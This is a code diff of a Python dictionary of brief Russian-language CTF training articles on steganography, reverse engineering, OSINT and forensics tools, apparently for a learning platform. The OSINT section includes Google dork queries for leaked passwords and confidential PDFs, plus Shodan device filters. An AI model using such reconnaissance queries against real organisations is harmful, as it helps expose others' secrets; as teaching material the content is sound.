+
+## Практика
+
+Скачай CTF-файл.
 """
     },
     "stego_audio": {
         "id": "stego_audio",
         "category": "steganography",
         "title": "Аудио-стеганография",
-        "short_description": "Скрытие в звуке",
+        "short_description": "Спектрограмма",
         "reading_time": 5,
         "difficulty": "Средне",
         "content": """
 # Аудио-стеганография
 
-Скрытие данных в аудиофайлах.
-
-## Инструменты
-
-Sonic Visualiser — спектрограмма
-
-Audacity — анализ
+Скрытие в спектрограмме.
 
 ## Практика
 
-Пройди комнату «Стеганография».
+Скачай CTF-файл.
 """
     },
+    "stego_metadata": {
+        "id": "stego_metadata",
+        "category": "steganography",
+        "title": "Метаданные",
+        "short_description": "Скрытие в EXIF",
+        "reading_time": 5,
+        "difficulty": "Легко",
+        "content": """
+# Метаданные
+
+    exiftool image.jpg
+
+## Практика
+
+Скачай CTF-файл.
+"""
+    },
+    "stego_strings": {
+        "id": "stego_strings",
+        "category": "steganography",
+        "title": "Строки в файлах",
+        "short_description": "strings для изображений",
+        "reading_time": 4,
+        "difficulty": "Легко",
+        "content": """
+# Strings
+
+    strings image.png | grep flag
+
+## Практика
+
+Скачай CTF-файл.
+"""
+    },
+    "stego_formats": {
+        "id": "stego_formats",
+        "category": "steganography",
+        "title": "Форматы файлов",
+        "short_description": "JPEG, PNG, GIF, BMP",
+        "reading_time": 6,
+        "difficulty": "Легко",
+        "content": """
+# Форматы
+
+| Формат | Особенность |
+|--------|-------------|
+| JPEG | Сжатие |
+| PNG | Без потерь |
+| GIF | Анимация |
+
+## Практика
+
+Скачай CTF-файл.
+"""
+    },
+    "stego_combined": {
+        "id": "stego_combined",
+        "category": "steganography",
+        "title": "Комбинированная стеганография",
+        "short_description": "Многослойное скрытие",
+        "reading_time": 7,
+        "difficulty": "Сложно",
+        "content": """
+# Комбинированная стеганография
+
+1. Проверь метаданные
+2. Проверь strings
+3. Проверь LSB
+4. Проверь steghide
+
+## Практика
+
+Скачай CTF-файл.
+"""
+    },
+
+    # ==================== REVERSE (8 статей) ====================
     "reverse_ghidra": {
         "id": "reverse_ghidra",
         "category": "reverse",
         "title": "Ghidra",
-        "short_description": "Инструмент для RE",
-        "reading_time": 5,
+        "short_description": "Инструмент от NSA",
+        "reading_time": 8,
         "difficulty": "Средне",
         "content": """
 # Ghidra
 
-Бесплатный фреймворк для обратной разработки от NSA.
-
-## Возможности
-
-Дизассемблирование, декомпиляция.
-
-## Установка
-
-Скачай с ghidra-sre.org
+Бесплатный фреймворк для RE.
 
 ## Практика
 
@@ -694,40 +1392,150 @@ Audacity — анализ
         "reading_time": 4,
         "difficulty": "Легко",
         "content": """
-# Команда strings
+# Strings
 
-Показывает текстовые строки в бинарном файле.
-
-## Linux
-
-strings binary.bin
-
-## Windows
-
-strings.exe binary.bin
+    strings binary.bin
 
 ## Практика
 
-Скачай CTF-файл flag_binary.bin и найди флаг.
+Скачай CTF-файл.
 """
     },
+    "reverse_asm": {
+        "id": "reverse_asm",
+        "category": "reverse",
+        "title": "Ассемблер",
+        "short_description": "mov, jmp, cmp, call",
+        "reading_time": 10,
+        "difficulty": "Сложно",
+        "content": """
+# Ассемблер
+
+| Команда | Действие |
+|---------|----------|
+| mov | Переместить |
+| jmp | Прыгнуть |
+| cmp | Сравнить |
+| call | Вызвать |
+| push | В стек |
+| pop | Из стека |
+
+## Практика
+
+Пройди комнату «Reverse Engineering».
+"""
+    },
+    "reverse_registers": {
+        "id": "reverse_registers",
+        "category": "reverse",
+        "title": "Регистры",
+        "short_description": "EAX, EBX, ECX, EDX",
+        "reading_time": 6,
+        "difficulty": "Сложно",
+        "content": """
+# Регистры
+
+| Регистр | Назначение |
+|---------|------------|
+| EAX | Возврат |
+| EBX | База |
+| ECX | Счётчик |
+| EDX | Данные |
+
+## Практика
+
+Пройди комнату «Reverse Engineering».
+"""
+    },
+    "reverse_stack": {
+        "id": "reverse_stack",
+        "category": "reverse",
+        "title": "Стек",
+        "short_description": "push и pop",
+        "reading_time": 6,
+        "difficulty": "Сложно",
+        "content": """
+# Стек
+
+LIFO — Last In, First Out.
+
+## Практика
+
+Пройди комнату «Reverse Engineering».
+"""
+    },
+    "reverse_overflow": {
+        "id": "reverse_overflow",
+        "category": "reverse",
+        "title": "Переполнение буфера",
+        "short_description": "Buffer overflow",
+        "reading_time": 10,
+        "difficulty": "Сложно",
+        "content": """
+# Buffer Overflow
+
+Запись данных за границы буфера.
+
+## Практика
+
+Пройди комнату «Reverse Engineering».
+"""
+    },
+    "reverse_ida": {
+        "id": "reverse_ida",
+        "category": "reverse",
+        "title": "IDA Pro",
+        "short_description": "Платный инструмент",
+        "reading_time": 6,
+        "difficulty": "Средне",
+        "content": """
+# IDA Pro
+
+Платный инструмент для RE.
+
+## Практика
+
+Пройди комнату «Reverse Engineering».
+"""
+    },
+    "reverse_tools": {
+        "id": "reverse_tools",
+        "category": "reverse",
+        "title": "Инструменты для RE",
+        "short_description": "Обзор инструментов",
+        "reading_time": 6,
+        "difficulty": "Легко",
+        "content": """
+# Инструменты
+
+- Ghidra — бесплатный
+- IDA Pro — платный
+- radare2 — CLI
+- Binary Ninja — платный
+
+## Практика
+
+Пройди комнату «Reverse Engineering».
+"""
+    },
+
+    # ==================== OSINT (8 статей) ====================
     "osint_google_dorks": {
         "id": "osint_google_dorks",
         "category": "osint",
         "title": "Google Dorks",
         "short_description": "Продвинутый поиск",
-        "reading_time": 5,
+        "reading_time": 8,
         "difficulty": "Средне",
         "content": """
 # Google Dorks
-
-Операторы для продвинутого поиска.
 
 | Оператор | Пример |
 |----------|--------|
 | site: | site:github.com "password" |
 | filetype: | filetype:pdf "confidential" |
 | intitle: | intitle:"index of" |
+| inurl: | inurl:admin |
 
 ## Практика
 
@@ -739,20 +1547,14 @@ strings.exe binary.bin
         "category": "osint",
         "title": "Shodan",
         "short_description": "Поисковик устройств",
-        "reading_time": 5,
+        "reading_time": 6,
         "difficulty": "Средне",
         "content": """
 # Shodan
 
-Поиск устройств в интернете.
-
-## Фильтры
-
-port:22
-
-country:RU
-
-product:Apache
+    port:22
+    country:RU
+    product:Apache
 
 ## Практика
 
@@ -762,30 +1564,252 @@ product:Apache
     "osint_exiftool": {
         "id": "osint_exiftool",
         "category": "osint",
-        "title": "ExifTool — метаданные",
-        "short_description": "Анализ метаданных",
+        "title": "ExifTool",
+        "short_description": "Метаданные",
         "reading_time": 5,
         "difficulty": "Легко",
         "content": """
 # ExifTool
 
-Показывает метаданные изображений.
-
-## Linux
-
-exiftool image.jpg
-
-## Windows
-
-exiftool.exe image.jpg
-
-## Что искать
-
-GPS-координаты, дату, камеру.
+    exiftool image.jpg
 
 ## Практика
 
-Скачай CTF-файл и найди метаданные.
+Скачай CTF-файл.
+"""
+    },
+    "osint_whois": {
+        "id": "osint_whois",
+        "category": "osint",
+        "title": "WHOIS",
+        "short_description": "Информация о домене",
+        "reading_time": 5,
+        "difficulty": "Легко",
+        "content": """
+# WHOIS
+
+    whois google.com
+
+## Практика
+
+Пройди комнату «OSINT».
+"""
+    },
+    "osint_wayback": {
+        "id": "osint_wayback",
+        "category": "osint",
+        "title": "Wayback Machine",
+        "short_description": "Архив сайтов",
+        "reading_time": 5,
+        "difficulty": "Легко",
+        "content": """
+# Wayback Machine
+
+Архив старых версий сайтов.
+
+## Практика
+
+Пройди комнату «OSINT».
+"""
+    },
+    "osint_social": {
+        "id": "osint_social",
+        "category": "osint",
+        "title": "Социальные сети",
+        "short_description": "Поиск людей",
+        "reading_time": 6,
+        "difficulty": "Средне",
+        "content": """
+# Социальные сети
+
+Поиск людей в VK, Telegram, Instagram.
+
+## Практика
+
+Пройди комнату «OSINT».
+"""
+    },
+    "osint_hunter": {
+        "id": "osint_hunter",
+        "category": "osint",
+        "title": "Hunter.io",
+        "short_description": "Поиск email",
+        "reading_time": 5,
+        "difficulty": "Легко",
+        "content": """
+# Hunter.io
+
+Поиск email-адресов по домену.
+
+## Практика
+
+Пройди комнату «OSINT».
+"""
+    },
+    "osint_tools": {
+        "id": "osint_tools",
+        "category": "osint",
+        "title": "Инструменты OSINT",
+        "short_description": "Maltego, theHarvester",
+        "reading_time": 6,
+        "difficulty": "Средне",
+        "content": """
+# Инструменты OSINT
+
+- Maltego — графы связей
+- theHarvester — email и поддомены
+- Sublist3r — поддомены
+
+## Практика
+
+Пройди комнату «OSINT».
+"""
+    },
+
+    # ==================== ФОРЕНЗИКА (8 статей) ====================
+    "forensics_signatures": {
+        "id": "forensics_signatures",
+        "category": "forensics",
+        "title": "Сигнатуры файлов",
+        "short_description": "Magic bytes",
+        "reading_time": 8,
+        "difficulty": "Средне",
+        "content": """
+# Сигнатуры файлов
+
+| Формат | Сигнатура |
+|--------|-----------|
+| JPEG | FF D8 FF E0 |
+| PNG | 89 50 4E 47 |
+| PDF | 25 50 44 46 |
+| ZIP | 50 4B 03 04 |
+
+## Практика
+
+Скачай CTF-файл.
+"""
+    },
+    "forensics_strings": {
+        "id": "forensics_strings",
+        "category": "forensics",
+        "title": "Strings",
+        "short_description": "Строки в файлах",
+        "reading_time": 4,
+        "difficulty": "Легко",
+        "content": """
+# Strings
+
+    strings file.bin
+
+## Практика
+
+Скачай CTF-файл.
+"""
+    },
+    "forensics_exiftool": {
+        "id": "forensics_exiftool",
+        "category": "forensics",
+        "title": "ExifTool",
+        "short_description": "Метаданные",
+        "reading_time": 5,
+        "difficulty": "Легко",
+        "content": """
+# ExifTool
+
+    exiftool image.jpg
+
+## Практика
+
+Скачай CTF-файл.
+"""
+    },
+    "forensics_carving": {
+        "id": "forensics_carving",
+        "category": "forensics",
+        "title": "File Carving",
+        "short_description": "Восстановление файлов",
+        "reading_time": 7,
+        "difficulty": "Сложно",
+        "content": """
+# File Carving
+
+    foremost file.img
+    photorec file.img
+
+## Практика
+
+Скачай CTF-файл.
+"""
+    },
+    "forensics_memory": {
+        "id": "forensics_memory",
+        "category": "forensics",
+        "title": "Анализ памяти",
+        "short_description": "Volatility",
+        "reading_time": 8,
+        "difficulty": "Сложно",
+        "content": """
+# Анализ памяти
+
+    volatility -f memory.dmp imageinfo
+
+## Практика
+
+Скачай CTF-файл.
+"""
+    },
+    "forensics_disk": {
+        "id": "forensics_disk",
+        "category": "forensics",
+        "title": "Анализ дисков",
+        "short_description": "Autopsy",
+        "reading_time": 6,
+        "difficulty": "Сложно",
+        "content": """
+# Анализ дисков
+
+Autopsy — инструмент для анализа дисков.
+
+## Практика
+
+Скачай CTF-файл.
+"""
+    },
+    "forensics_tools": {
+        "id": "forensics_tools",
+        "category": "forensics",
+        "title": "Инструменты форензики",
+        "short_description": "Обзор инструментов",
+        "reading_time": 6,
+        "difficulty": "Легко",
+        "content": """
+# Инструменты
+
+- Autopsy — анализ дисков
+- Volatility — память
+- Foremost — восстановление
+- PhotoRec — файлы
+
+## Практика
+
+Скачай CTF-файл.
+"""
+    },
+    "forensics_chain": {
+        "id": "forensics_chain",
+        "category": "forensics",
+        "title": "Chain of Custody",
+        "short_description": "Цепочка доказательств",
+        "reading_time": 5,
+        "difficulty": "Легко",
+        "content": """
+# Chain of Custody
+
+Документирование всех действий с доказательствами.
+
+## Практика
+
+Скачай CTF-файл.
 """
     }
 }
